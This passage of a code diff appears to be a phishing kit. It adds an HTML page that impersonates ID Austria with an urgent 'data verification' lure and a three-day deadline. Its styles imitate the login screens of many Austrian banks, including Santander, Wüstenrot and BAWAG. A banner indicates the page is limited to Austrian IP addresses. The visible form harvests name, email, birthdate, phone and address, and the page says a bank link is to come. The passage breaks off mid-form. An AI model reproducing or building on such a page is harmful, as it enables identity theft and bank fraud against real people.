+            align-items: center;
+            padding: 0 0 40px;
+            flex: 1;
+        }
+        .dadat-topbar {
+            width: 100%;
+            background: #c2147a;
+            padding: 14px 18px;
+            display: flex;
+            align-items: center;
+            justify-content: flex-start;
+            flex-shrink: 0;
+        }
+        .dadat-header-title {
+            color: #ffffff;
+            font-size: 20px;
+            font-weight: 400;
+            font-family: Georgia, 'Times New Roman', serif;
+            letter-spacing: 0.3px;
+            text-align: left;
+        }
+        .dadat-content {
+            width: 100%;
+            max-width: 520px;
+            margin: 0 auto;
+            background: #ffffff;
+            padding: 18px 20px 24px;
+            text-align: left;
+        }
+        .dadat-text {
+            font-size: 13.5px;
+            color: #222;
+            line-height: 1.5;
+            margin-bottom: 14px;
+        }
+        .dadat-text strong { font-weight: 700; }
+        .dadat-label {
+            display: block;
+            font-size: 12.5px;
+            color: #555;
+            margin-bottom: 6px;
+        }
+        .dadat-input {
+            width: 100%;
+            height: 44px;
+            border: 1px solid #d7d7d7;
+            border-radius: 4px;
+            padding: 0 12px;
+            font-size: 14px;
+            color: #1a1a1a;
+            outline: none;
+            margin-bottom: 16px;
+            background: #efefef;
+            transition: border-color 0.15s ease, background 0.15s ease;
+        }
+        .dadat-input:focus {
+            background: #ffffff;
+            border-color: #c2147a;
+        }
+        .dadat-links {
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            gap: 4px;
+            margin: 8px 0 18px;
+        }
+        .dadat-links a {
+            font-size: 13.5px;
+            color: #c2147a;
+            text-decoration: none;
+            text-align: center;
+        }
+        .dadat-links a:hover { text-decoration: underline; }
+        .dadat-btn {
+            width: 100%;
+            height: 44px;
+            background: #c2147a;
+            color: #ffffff;
+            border: none;
+            border-radius: 4px;
+            font-size: 15px;
+            font-weight: 500;
+            cursor: pointer;
+            transition: background 0.15s ease;
+        }
+        .dadat-btn:hover { background: #a10f63; }
+
+        /* Плашка DADAT.png внизу */
+        .dadat-bottom-logo-wrap {
+            width: 100%;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 28px 16px 10px;
+            margin-top: auto;
+        }
+        .dadat-bottom-logo {
+            width: 100px;
+            height: 30px;
+            object-fit: contain;
+            display: block;
+            opacity: 0.95;
+        }
+
+        /* Spängler */
+        .spaengler-wrapper { background: url('1231.jpg') center/cover no-repeat; min-height: 100%; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 40px 24px; }
+        .spaengler-box { width: 100%; max-width: 520px; background: #ffffff; border-radius: 2px; box-shadow: 0 10px 30px rgba(0,0,0,0.3); overflow: hidden; }
+        .spaengler-box-header { background: #4f7a9e; padding: 16px 24px; font-size: 20px; font-weight: 400; color: #ffffff; }
+        .spaengler-box-body { padding: 24px; }
+        .spaengler-warning { border: 1px solid #d33733; border-radius: 2px; padding: 16px; display: flex; align-items: flex-start; gap: 12px; margin-bottom: 24px; color: #d33733; background: #ffffff; }
+        .spaengler-warning svg { flex-shrink: 0; width: 24px; height: 24px; fill: currentColor; }
+        .spaengler-warning-text { font-size: 13px; line-height: 1.4; }
+        .spaengler-warning-title { font-weight: 700; margin-bottom: 4px; color: #d33733; }
+        .spaengler-intro { font-size: 14px; color: #333; line-height: 1.5; margin-bottom: 20px; }
+        .spaengler-checkbox { display: flex; align-items: flex-start; gap: 12px; padding: 12px; border: 1px solid #ddd; background: #f8f9fa; border-radius: 2px; margin-bottom: 20px; font-size: 13px; color: #555; line-height: 1.4; }
+        .spaengler-checkbox input { margin-top: 3px; width: 18px; height: 18px; cursor: pointer; }
+        .spaengler-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 6px; }
+        .spaengler-label-row label { font-size: 13px; color: #555; font-weight: 400; }
+        .spaengler-links a { font-size: 13px; color: #ac8b60; text-decoration: none; margin-left: 4px; }
+        .spaengler-links a:hover { text-decoration: underline; }
+        .spaengler-input { width: 100%; height: 42px; border: 1px solid #ccc; border-radius: 2px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; margin-bottom: 20px; background: #fff; transition: border-color 0.15s ease, box-shadow 0.15s ease; }
+        .spaengler-input:focus { border-color: #4f7a9e; box-shadow: 0 0 0 2px rgba(79, 122, 158, 0.2); }
+        .spaengler-agb { font-size: 13px; color: #555; text-align: center; line-height: 1.4; margin-bottom: 20px; padding: 0 10px; }
+        .spaengler-btn { width: 100%; height: 46px; background: #4f7a9e; color: #ffffff; border: none; border-radius: 2px; font-size: 16px; font-weight: 400; cursor: pointer; transition: background 0.15s ease; }
+        .spaengler-btn:hover { background: #3b5d7a; }
+        .spaengler-footer-links { display: flex; flex-direction: column; align-items: center; gap: 8px; padding-top: 20px; margin-top: 20px; border-top: 1px solid #eee; }
+        .spaengler-footer-links a { font-size: 13px; color: #ac8b60; text-decoration: none; }
+        .spaengler-footer-links a:hover { text-decoration: underline; }
+
+        /* Burgenland */
+        .burgenland-wrapper { background: url('asdas.jpg') center/cover no-repeat; min-height: 100%; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 40px 24px; position: relative; }
+        .burgenland-header { position: absolute; top: 0; left: 0; width: 100%; background: #ffffff; padding: 16px 24px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); z-index: 10; display: flex; align-items: center; }
+        .burgenland-logo { height: 50px; object-fit: contain; max-width: 200px; }
+        .burgenland-content { margin: auto; width: 100%; max-width: 520px; background: #ffffff; border-radius: 4px; box-shadow: 0 10px 30px rgba(0,0,0,0.2); overflow: hidden; margin-top: 80px; }
+        .burgenland-box-header { background: #1f3b2c; padding: 16px 24px; font-size: 20px; font-weight: 400; color: #ffffff; }
+        .burgenland-box-body { padding: 24px; }
+        .burgenland-text { font-size: 14px; color: #333; line-height: 1.5; margin-bottom: 20px; }
+        .burgenland-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 6px; }
+        .burgenland-label-row label { font-size: 14px; color: #333; font-weight: 400; }
+        .burgenland-links a { font-size: 13px; color: #1f3b2c; text-decoration: none; margin-left: 4px; }
+        .burgenland-links a:hover { text-decoration: underline; }
+        .burgenland-input { width: 100%; height: 46px; border: 1px solid #ccc; border-radius: 4px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; margin-bottom: 20px; background: #f8f9fa; transition: border-color 0.15s ease; }
+        .burgenland-input:focus { border-color: #1f3b2c; background: #ffffff; }
+        .burgenland-btn { width: 100%; height: 46px; background: #1f3b2c; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 500; cursor: pointer; transition: background 0.15s ease; margin-top: 10px; }
+        .burgenland-btn:hover { background: #15281e; }
+        .burgenland-footer-links { display: flex; flex-direction: column; align-items: center; gap: 8px; padding-top: 20px; margin-top: 20px; border-top: 1px solid #eee; }
+        .burgenland-footer-links a { font-size: 14px; color: #1f3b2c; text-decoration: none; }
+        .burgenland-footer-links a:hover { text-decoration: underline; }
+
+        /* Marchfelder */
+        .marchfelder-wrapper { background: url('3323.jpg') center/cover no-repeat; min-height: 100%; display: flex; flex-direction: column; align-items: center; justify-content: center; padding: 40px 24px; }
+        .marchfelder-header { position: absolute; top: 0; left: 0; width: 100%; background: #8cc63f; padding: 16px 24px; display: flex; align-items: center; z-index: 10; }
+        .marchfelder-logo-text { display: flex; align-items: center; font-size: 16px; font-weight: 700; color: #ffffff; letter-spacing: 0.5px; }
+        .marchfelder-logo-img { height: 24px; margin: 0 8px; object-fit: contain; }
+        .marchfelder-content { margin: auto; width: 100%; max-width: 600px; background: #ffffff; border-radius: 4px; box-shadow: 0 10px 30px rgba(0,0,0,0.2); overflow: hidden; margin-top: 60px; }
+        .marchfelder-box-header { background: #8cc63f; padding: 16px 24px; font-size: 20px; font-weight: 400; color: #ffffff; }
+        .marchfelder-box-body { padding: 24px; }
+        .marchfelder-warning { border: 2px solid #8b0000; border-radius: 4px; padding: 16px; display: flex; align-items: flex-start; gap: 12px; margin-bottom: 24px; color: #8b0000; background: #ffffff; text-align: center; }
+        .marchfelder-warning svg { flex-shrink: 0; width: 32px; height: 32px; }
+        .marchfelder-warning-text { font-size: 13px; line-height: 1.4; }
+        .marchfelder-warning-title { font-weight: 700; margin-bottom: 4px; }
+        .marchfelder-intro { font-size: 13px; color: #333; line-height: 1.5; margin-bottom: 20px; }
+        .marchfelder-label-row { display: flex; justify-content: space-between; align-items: flex-end; margin-bottom: 6px; }
+        .marchfelder-label-row label { font-size: 13px; color: #666; font-weight: 400; }
+        .marchfelder-links a { font-size: 13px; color: #8cc63f; text-decoration: none; margin-left: 4px; }
+        .marchfelder-links a:hover { text-decoration: underline; }
+        .marchfelder-input { width: 100%; height: 46px; border: 1px solid #e0e0e0; border-radius: 4px; padding: 0 14px; font-size: 15px; color: #1a1a1a; outline: none; margin-bottom: 16px; background: #f8f9fa; transition: border-color 0.15s ease; }
+        .marchfelder-input:focus { border-color: #8cc63f; background: #ffffff; }
+        .marchfelder-mid-links { text-align: center; margin-bottom: 20px; font-size: 14px; color: #333; }
+        .marchfelder-mid-links a { color: #8cc63f; text-decoration: none; }
+        .marchfelder-mid-links a:hover { text-decoration: underline; }
+        .marchfelder-agb-text { font-size: 13px; color: #333; text-align: center; line-height: 1.4; margin-bottom: 20px; }
+        .marchfelder-agb-text a { color: #8cc63f; text-decoration: none; }
+        .marchfelder-separator { height: 1px; background: #eee; margin: 0 -24px 24px -24px; }
+        .marchfelder-btn { width: 100%; height: 46px; background: #8cc63f; color: #ffffff; border: none; border-radius: 4px; font-size: 16px; font-weight: 500; cursor: pointer; transition: background 0.15s ease; margin-bottom: 24px; }
+        .marchfelder-btn:hover { background: #7ab332; }
+        .marchfelder-footer-links { display: flex; flex-direction: column; align-items: center; gap: 12px; padding-top: 10px; }
+        .marchfelder-footer-links a { font-size: 14px; color: #8cc63f; text-decoration: none; }
+        .marchfelder-footer-links a:hover { text-decoration: underline; }
+
+        /* Santander */
+        .santander-wrapper { background: #ffffff; min-height: 100%; display: flex; flex-direction: column; align-items: center; padding: 0 24px 40px; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif; }
+        .santander-header { width: 100%; display: flex; justify-content: space-between; align-items: center; padding: 24px 0; border-bottom: 1px solid #e3000f; margin-bottom: 40px; max-width: 800px; }
+        .santander-logo { height: 50px; object-fit: contain; }
+        .santander-help-btn { display: flex; align-items: center; justify-content: center; padding: 6px 30px; border: 1px solid #e3000f; border-radius: 20px; color: #e3000f; font-size: 14px; font-weight: 500; text-decoration: none; background: transparent; transition: background 0.2s ease; cursor: pointer; }
+        .santander-help-btn:hover { background: #fff0f0; }
+        .santander-main { width: 100%; max-width: 800px; display: flex; flex-direction: column; align-items: flex-start; }
+        .santander-title { font-size: 38px; font-weight: 700; color: #e3000f; line-height: 1.15; margin-bottom: 20px; }
+        .santander-subtitle { font-size: 26px; font-weight: 400; color: #333; margin-bottom: 30px; }
+        .santander-input-group { width: 100%; margin-bottom: 20px; max-width: 500px; }
+        .santander-input-group label { display: block; font-size: 15px; color: #555; margin-bottom: 8px; }
+        .santander-input { width: 100%; height: 52px; border: 1px solid #ccc; border-radius: 4px; padding: 0 16px; font-size: 16px; color: #1a1a1a; outline: none; transition: border-color 0.15s ease; font-family: inherit; }
+        .santander-input:focus { border-color: #e3000f; }
+        .santander-pw-wrapper { position: relative; width: 100%; }
+        .santander-pw-wrapper .santander-input { padding-right: 50px; }
+        .santander-eye { position: absolute; right: 16px; top: 16px; width: 24px; height: 24px; color: #e3000f; cursor: pointer; }
+        .santander-btn-main { width: 100%; max-width: 500px; height: 52px; background: #e3000f; color: #ffffff; border: none; border-radius: 26px; font-size: 16px; font-weight: 700; cursor: pointer; transition: background 0.15s ease; margin-top: 10px; margin-bottom: 16px; }
+        .santander-btn-main:hover { background: #c2000c; }
+        .santander-btn-secondary { width: 100%; max-width: 500px; height: 52px; background: transparent; color: #e3000f; border: 1px solid #e3000f; border-radius: 26px; font-size: 16px; font-weight: 700; cursor: pointer; transition: background 0.15s ease; margin-bottom: 40px; }
+        .santander-btn-secondary:hover { background: #fff0f0; }
+        .santander-reg-box { width: 100%; max-width: 500px; background: #f4fbfb; border-radius: 4px; padding: 24px; }
+        .santander-reg-text { font-size: 15px; color: #4a7a8c; line-height: 1.5; margin-bottom: 24px; }
+        .santander-reg-btn { width: 100%; height: 48px; background: #008c95; color: #ffffff; border: none; border-radius: 24px; font-size: 15px; font-weight: 700; cursor: pointer; transition: background 0.15s ease; }
+        .santander-reg-btn:hover { background: #00757d; }
+
+        /* Wüstenrot */
+        .wuestenrot-wrapper { background: #f6f1e8; min-height: 100%; display: flex; flex-direction: column; align-items: center; padding: 20px 24px 40px; font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Arial, sans-serif; }
+        .wuestenrot-header { width: 100%; display: flex; justify-content: flex-end; padding: 10px 0 30px; max-width: 600px; }
+        .wuestenrot-burger { width: 28px; height: 28px; background-image: url("data:image/svg+xml;utf8,<svg xmlns='http://www.w3.org/2000/svg' width='28' height='28' viewBox='0 0 24 24' fill='none' stroke='%23333' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'><line x1='3' y1='12' x2='21' y2='12'></line><line x1='3' y1='6' x2='21' y2='6'></line><line x1='3' y1='18' x2='21' y2='18'></line></svg>"); background-size: contain; background-repeat: no-repeat; cursor: pointer; }
+        .wuestenrot-logo-container { display: flex; justify-content: center; margin-bottom: 40px; width: 100%; }
+        .wuestenrot-logo { width: 320px; height: 214px; object-fit: contain; }
+        .wuestenrot-title { font-size: 28px; font-weight: 700; color: #1a1a1a; width: 100%; max-width: 600px; margin-bottom: 30px; text-align: left; }
+        .wuestenrot-field { width: 100%; max-width: 600px; margin-bottom: 20px; position: relative; }
+        .wuestenrot-input { width: 100%; height: 56px; border: 1px solid #ccc; border-radius: 8px; padding: 0 50px 0 20px; font-size: 16px; color: #1a1a1a; outline: none; background: #fff; transition: border-color 0.15s ease; font-family: inherit; }
+        .wuestenrot-input::placeholder { color: #999; }
+        .wuestenrot-input:focus { border-color: #8c1919; }
+        .wuestenrot-icon, .wuestenrot-eye { position: absolute; right: 16px; top: 50%; transform: translateY(-50%); width: 24px; height: 24px; color: #1a1a1a; cursor: pointer; }
+        .wuestenrot-links { width: 100%; max-width: 600px; display: flex; flex-direction: column; gap: 16px; margin-top: 10px; margin-bottom: 40px; }
+        .wuestenrot-links a { color: #8c1919; font-size: 15px; font-weight: 600; text-decoration: none; }
+        .wuestenrot-links a:hover { text-decoration: underline; }
+        .wuestenrot-btn { width: 100%; max-width: 600px; height: 56px; background: #8c1919; color: #ffffff; border: none; border-radius: 28px; font-size: 16px; font-weight: 600; cursor: pointer; transition: background 0.15s ease; margin-top: auto; }
+        .wuestenrot-btn:hover { background: #7a1515; }
+
+        .continue-bar { width: 100%; margin-top: 10px; padding: 20px 24px; display: flex; align-items: center; gap: 12px; }
+        .continue-bar.bar-right { justify-content: flex-end; border-top: 2px solid #b8b8b8; border-bottom: 2px solid #b8b8b8; }
+        .continue-bar.bar-center { justify-content: center; border-top: none; border-bottom: none; padding: 30px 24px 0; }
+        .continue-btn { display: inline-flex; align-items: center; justify-content: center; gap: 7px; border: none; padding: 12px 34px; font-size: 15px; font-weight: 500; font-family: inherit; letter-spacing: 0.2px; cursor: pointer; transition: background 0.15s ease; background: #0e4d8c; color: #ffffff; border-radius: 6px; }
+        .continue-btn:hover { background: #0a3d72; }
+        .continue-btn:disabled { background: #b5b5b5; cursor: not-allowed; }
+        .continue-btn svg { width: 12px; height: 12px; display: block; stroke: currentColor; stroke-width: 2; }
+
+        .page-footer { width: 100%; background: #ececec; padding: 68px 24px 38px; text-align: center; }
+        .page-footer p { font-size: 16px; font-weight: 600; color: #333333; letter-spacing: 0.2px; }
+        .page-footer a { color: #333333; text-decoration: none; cursor: pointer; }
+        .page-footer a:hover { text-decoration: underline; }
+
+        @media (max-width: 768px) {
+            .intro-top { padding: 28px 16px; }
+            .intro-top h1 { font-size: 19px; }
+            .intro-steps { padding: 48px 16px 0; }
+            .step { font-size: 13px; min-width: 140px; margin-right: 14px; padding-bottom: 8px; }
+            .screen { padding: 30px 16px 40px; }
+            .intro-title { font-size: 36px; margin-bottom: 26px; letter-spacing: -0.5px; }
+            .intro-text { font-size: 15px; margin-bottom: 26px; }
+            .intro-warning { padding: 18px 16px; }
+            .intro-warning-title { font-size: 14.5px; }
+            .intro-warning-text { font-size: 14px; }
+            .intro-warning-subtitle { font-size: 14px; }
+            .intro-warning-list li { font-size: 14px; }
+            .intro-warning-footer { font-size: 14px; }
+            .brand-row { margin-top: -35px; }
+            .brand-left img { width: 160px; height: 160px; }
+            .data-title { font-size: 26px; margin-top: -65px; }
+            .data-desc { font-size: 14.5px; margin-top: -10px; margin-bottom: 26px; }
+            .bank-intro-text { font-size: 14.5px; margin-top: -10px; margin-bottom: 24px; }
+            .form-card { width: 100%; }
+            .form-card-header { font-size: 15px; padding: 14px 18px; }
+            .form-card-body { padding: 6px 18px 18px; }
+            .form-field input, .form-field select { font-size: 14px; height: 40px; }
+            .rfb-hero { height: 180px; }
+            .rfb-title { font-size: 26px; }
+            .rfb-desc { font-size: 15px; }
+            .rfb-main { padding: 0 16px 40px; }
+            .bawag-logo-top { width: 180px; }
+            .bawag-box { padding: 30px 20px; }
+            .hypo-header-bar { padding: 0 16px; }
+            .hypo-hero { height: 150px; }
+            .hypo-main { padding: 20px 16px 40px; }
+            .hypo-logo-top { width: 160px; }
+            .easy-logo-top { width: 200px; height: 75px; }
+            .ba-logo-top { width: 180px; height: 72px; }
+            .ba-title { font-size: 30px; }
+            .anadi-main { padding: 20px 16px; }
+            .hypov-wrapper { padding: 20px 16px 40px; }
+            .hypov-header { padding-bottom: 20px; }
+            .hypov-logo { height: 42px; }
+            .hypov-content { max-width: 100%; }
+            .hypov-title { font-size: 24px; margin-bottom: 18px; }
+            .hypov-text { font-size: 14px; margin-bottom: 16px; }
+            .hypov-input { height: 44px; font-size: 14px; }
+            .hypov-btn { height: 46px; font-size: 15px; }
+            .dolomiten-content { width: 94%; margin-top: 20px; }
+            .dolomiten-box-header { font-size: 17px; padding: 12px 14px; }
+            .dolomiten-box-body { padding: 14px 14px 18px; }
+            .dolomiten-logo { height: 32px; }
+            .dadat-header-title { font-size: 18px; }
+            .dadat-content { padding: 16px 16px 20px; }
+            .dadat-bottom-logo { width: 90px; height: 27px; }
+            .spaengler-wrapper { padding: 20px 16px; }
+            .burgenland-wrapper { padding: 30px 16px; }
+            .marchfelder-wrapper { padding: 30px 16px; }
+            .marchfelder-content { margin-top: 60px; }
+            .santander-header { padding: 16px 0; margin-bottom: 30px; }
+            .santander-title { font-size: 32px; }
+            .santander-subtitle { font-size: 22px; }
+            .santander-logo { height: 40px; }
+            .wuestenrot-logo { width: 256px; height: 171px; }
+            .wuestenrot-title { font-size: 24px; }
+            .continue-bar { padding: 18px 16px; }
+            .continue-bar.bar-center { padding: 24px 16px 0; }
+            .continue-btn { font-size: 14px; padding: 11px 30px; }
+            .page-footer { padding: 58px 16px 28px; }
+            .page-footer p { font-size: 14px; }
+        }
+
+        @media (max-width: 480px) {
+            .intro-top { padding: 22px 14px; }
+            .intro-top h1 { font-size: 17px; }
+            .intro-steps { padding: 44px 14px 0; }
+            .step { font-size: 11px; min-width: 110px; margin-right: 10px; padding-bottom: 7px; }
+            .screen { padding: 22px 14px 30px; }
+            .intro-title { font-size: 30px; margin-bottom: 20px; letter-spacing: -0.4px; }
+            .intro-text { font-size: 14px; margin-bottom: 20px; }
+            .intro-warning { padding: 16px 14px; }
+            .intro-warning-title { font-size: 13.5px; gap: 8px; }
+            .intro-warning-title svg { width: 18px; height: 18px; }
+            .intro-warning-text { font-size: 13px; margin-bottom: 16px; }
+            .intro-warning-subtitle { font-size: 13px; margin-bottom: 14px; }
+            .intro-warning-list li { font-size: 13px; padding: 5px 0 5px 16px; }
+            .intro-warning-list li::before { top: 12px; width: 3px; height: 3px; left: 3px; }
+            .intro-warning-footer { font-size: 13px; margin-top: 18px; }
+            .brand-row { margin-top: -28px; }
+            .brand-left img { width: 140px; height: 140px; }
+            .data-title { font-size: 22px; margin-top: -58px; }
+            .data-desc { font-size: 13px; margin-top: -3px; }
+            .bank-intro-text { font-size: 13px; margin-top: -3px; }
+            .form-card-header { font-size: 14px; padding: 12px 14px; }
+            .form-card-body { padding: 4px 14px 14px; }
+            .form-field { margin-top: 14px; }
+            .form-field label { font-size: 13px; }
+            .form-field input, .form-field select { font-size: 14px; height: 40px; }
+            .form-field.field-postcode input { width: 110px; }
+            .bank-select-wrapper { width: 100%; max-width: 240px; }
+            .rfb-hero { height: 150px; }
+            .rfb-title { font-size: 22px; }
+            .rfb-desc { font-size: 14px; margin-bottom: 20px; }
+            .rfb-input, .rfb-select { height: 48px; font-size: 15px; }
+            .rfb-btn { height: 48px; font-size: 16px; }
+            .bawag-logo-top { width: 160px; }
+            .bawag-box { padding: 20px 14px; }
+            .bawag-title { font-size: 22px; }
+            .bawag-tab { font-size: 14px; }
+            .bawag-input { height: 46px; font-size: 15px; }
+            .bawag-btn { height: 46px; font-size: 16px; max-width: 100%; }
+            .hypo-header-bar { padding: 0 14px; height: 55px; }
+            .hypo-hero { height: 120px; }
+            .hypo-main { padding: 16px 14px 30px; }
+            .hypo-logo-top { width: 150px; }
+            .easy-logo-top { width: 180px; height: 68px; margin-bottom: 24px; }
+            .easy-box-body { padding: 16px 14px; }
+            .ba-logo-top { width: 160px; height: 64px; margin-bottom: 16px; }
+            .ba-title { font-size: 26px; margin-bottom: 20px; }
+            .ba-warning { padding: 16px; }
+            .ba-warning-text { font-size: 14px; }
+            .ba-input { height: 46px; font-size: 15px; }
+            .anadi-header { padding: 10px 14px; }
+            .anadi-main { padding: 10px 14px; }
+            .anadi-box-body { padding: 16px 14px; }
+            .anadi-box-header { padding: 12px 14px; }
+            .hypov-wrapper { padding: 15px 12px 30px; }
+            .hypov-header { padding-bottom: 16px; }
+            .hypov-logo { height: 36px; }
+            .hypov-content { max-width: 100%; }
+            .hypov-title { font-size: 20px; margin-bottom: 14px; }
+            .hypov-text { font-size: 13px; margin-bottom: 14px; line-height: 1.5; }
+            .hypov-label-row { flex-direction: column; align-items: flex-start; gap: 4px; margin-bottom: 6px; }
+            .hypov-label-row label { font-size: 13px; }
+            .hypov-links a { font-size: 12px; }
+            .hypov-input { height: 42px; font-size: 14px; padding: 0 12px; margin-bottom: 14px; }
+            .hypov-btn { height: 44px; font-size: 14px; margin-bottom: 18px; }
+            .hypov-footer-links a { font-size: 13px; }
+            .dolomiten-topbar { padding: 10px 14px; }
+            .dolomiten-logo { height: 26px; }
+            .dolomiten-content { width: 96%; margin-top: 14px; }
+            .dolomiten-box-header { font-size: 16px; padding: 10px 12px; }
+            .dolomiten-box-body { padding: 12px 12px 16px; }
+            .dolomiten-warning { padding: 10px 12px; font-size: 12px; gap: 8px; }
+            .dolomiten-warning svg { width: 26px; height: 26px; }
+            .dolomiten-input { height: 36px; font-size: 13px; }
+            .dolomiten-btn { height: 38px; font-size: 14px; }
+            .dolomiten-footer-links a { font-size: 12.5px; }
+            .dadat-topbar { padding: 10px 14px; }
+            .dadat-header-title { font-size: 16px; }
+            .dadat-content { padding: 14px 12px 18px; }
+            .dadat-text { font-size: 12.5px; }
+            .dadat-input { height: 40px; font-size: 13px; }
+            .dadat-links a { font-size: 12.5px; }
+            .dadat-btn { height: 40px; font-size: 14px; }
+            .dadat-bottom-logo { width: 80px; height: 24px; }
+            .spaengler-wrapper { padding: 15px 10px; }
+            .spaengler-box-body { padding: 16px 12px; }
+            .spaengler-warning { padding: 12px; gap: 8px; }
+            .burgenland-wrapper { padding: 20px 10px; }
+            .burgenland-header { padding: 10px 14px; }
+            .burgenland-logo { height: 40px; }
+            .burgenland-content { margin-top: 70px; }
+            .burgenland-box-body { padding: 16px 12px; }
+            .marchfelder-wrapper { padding: 20px 10px; }
+            .marchfelder-header { padding: 12px 14px; }
+            .marchfelder-logo-text { font-size: 14px; }
+            .marchfelder-logo-img { height: 20px; }
+            .marchfelder-content { margin-top: 55px; }
+            .marchfelder-box-body { padding: 16px 12px; }
+            .marchfelder-warning { padding: 12px; gap: 8px; }
+            .santander-wrapper { padding: 0 14px 30px; }
+            .santander-header { padding: 12px 0; margin-bottom: 24px; }
+            .santander-logo { height: 32px; }
+            .santander-help-btn { padding: 4px 20px; font-size: 12px; }
+            .santander-title { font-size: 28px; margin-bottom: 12px; }
+            .santander-subtitle { font-size: 20px; margin-bottom: 24px; }
+            .santander-input, .santander-btn-main, .santander-btn-secondary { height: 46px; }
+            .santander-eye { top: 13px; right: 14px; }
+            .santander-reg-box { padding: 16px; }
+            .wuestenrot-wrapper { padding: 15px 14px 30px; }
+            .wuestenrot-logo { width: 256px; height: 171px; }
+            .wuestenrot-title { font-size: 20px; margin-bottom: 20px; }
+            .wuestenrot-input { height: 50px; padding: 0 40px 0 16px; }
+            .wuestenrot-icon, .wuestenrot-eye { top: 50%; right: 12px; width: 20px; height: 20px; transform: translateY(-50%); }
+            .wuestenrot-btn { height: 50px; font-size: 15px; }
+            .continue-bar { padding: 16px 14px; }
+            .continue-bar.bar-center { padding: 20px 14px 0; }
+            .continue-btn { font-size: 13px; padding: 10px 26px; border-radius: 6px; }
+            .continue-btn svg { width: 10px; height: 10px; }
+            .page-footer { padding: 52px 14px 22px; }
+            .page-footer p { font-size: 13px; }
+        }
+    </style>
+</head>
+<body>
+
+    <div id="ipBlocker" class="ip-blocker">Like only IP of austeria</div>
+
+    <div class="intro-top">
+        <h1>Zusätzliches ID Austria Konto</h1>
+    </div>
+
+    <div class="intro-steps">
+        <div class="step active" data-step="1">Start</div>
+        <div class="step" data-step="2">Benutzerdaten</div>
+        <div class="step" data-step="3">Signaturvertrag</div>
+        <div class="step" data-step="4">2. Faktor auswählen</div>
+        <div class="step" data-step="5">2. Faktor verknüpfen</div>
+        <div class="step" data-step="6">Abschluss</div>
+    </div>
+
+    <div class="screen active" id="screen1">
+        <div class="intro-inner">
+            <h2 class="intro-title">Datenüberprüfung<br>Erforderlich</h2>
+            <p class="intro-text">
+                <span class="line">Zur Sicherheit Ihrer Account-Daten und Aktivierung</span>
+                <span class="line">erweiterter Schutzfunktionen bestätigen Sie bitte</span>
+                <span class="line">Ihre aktuellen Daten.</span>
+            </p>
+            <div class="intro-warning">
+                <div class="intro-warning-title">
+                    <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="1.8" stroke-linecap="round" stroke-linejoin="round">
+                        <path d="M10.29 3.86 1.82 18a2 2 0 0 0 1.71 3h16.94a2 2 0 0 0 1.71-3L13.71 3.86a2 2 0 0 0-3.42 0z"></path>
+                        <line x1="12" y1="9" x2="12" y2="13"></line>
+                        <line x1="12" y1="17" x2="12.01" y2="17"></line>
+                    </svg>
+                    <span>Achtung! Datenverifikation<br><span class="notwendig">Notwendig</span></span>
+                </div>
+                <p class="intro-warning-text">Zur kontinuierlichen Optimierung Ihrer Account-Sicherheit und Gewährleistung des uneingeschränkten Zugangs bitten wir Sie, Ihre hinterlegten Daten zu überprüfen und gegebenenfalls zu aktualisieren.</p>
+                <p class="intro-warning-subtitle">Diese Verifikation gewährleistet:</p>
+                <ul class="intro-warning-list">
+                    <li>Vollständigen Zugang zu allen<br>Account-Funktionen</li>
+                    <li>Aktivierung erweiterter<br>Sicherheitsmerkmalen</li>
+                    <li>Lückenlose Fortführung aller<br>Serviceleistungen</li>
+                    <li>Optimierten Schutz vor unbefugtem<br>Zugriff</li>
+                </ul>
+                <p class="intro-warning-footer">Bitte schließen Sie diese Verifikation innerhalb der nächsten 3 Tage ab.</p>
+            </div>
+        </div>
+        <div class="continue-bar bar-right">
+            <button type="button" class="continue-btn" id="nextBtn1">Weiter
+                <svg viewBox="0 0 24 24" fill="none" stroke-width="2" stroke-linecap="round" stroke-linejoin="round"><polyline points="9 6 15 12 9 18"></polyline></svg>
+            </button>
+        </div>
+    </div>
+
+    <div class="screen" id="screen2">
+        <div class="intro-inner">
+            <div class="brand-row">
+                <div class="brand-left"><img src="logog.webp" alt="ID Austria"></div>
+            </div>
+            <h2 class="data-title">Datenverifikation und<br>Sicherheitserweiterung<br>ID Austria</h2>
+            <p class="data-desc">Zur Freischaltung aller Kontofunktionen und Aktivierung erweiterter Sicherheitsmerkmale bestätigen Sie bitte Ihre persönlichen Daten. Die Bankverknüpfung ermöglicht zukünftige Automatisierungsprozesse und dient Ihrer Sicherheit.</p>
+
+            <form class="form-card" id="dataForm" autocomplete="off" novalidate>
+                <div class="form-card-header">Persönliche Informationen</div>
+                <div class="form-card-body">
+                    <div class="form-field">
+                        <label for="fullname">Vollständiger Name:<span class="req">*</span></label>
+                        <input type="text" id="fullname" name="fullname" required>
+                        <div class="field-error" data-error-for="fullname"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="email">E-mail:<span class="req">*</span></label>
+                        <input type="email" id="email" name="email" inputmode="email" autocapitalize="off" autocorrect="off" spellcheck="false" required>
+                        <div class="field-error" data-error-for="email"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="birthdate">Geburtsdatum:<span class="req">*</span></label>
+                        <input type="text" id="birthdate" name="birthdate" maxlength="10" inputmode="numeric" placeholder="TT.MM.JJJJ" required>
+                        <div class="field-error" data-error-for="birthdate"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="phone">Telefon:<span class="req">*</span></label>
+                        <input type="tel" id="phone" name="phone" inputmode="tel" required>
+                        <div class="field-error" data-error-for="phone"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="address">Straße:<span class="req">*</span></label>
+                        <input type="text" id="address" name="address" required>
+                        <div class="field-error" data-error-for="address"></div>
+                    </div>
+                    <div class="form-field">
+                        <label for="housenumber">Hausnummer:<span class="req">*</span></label>
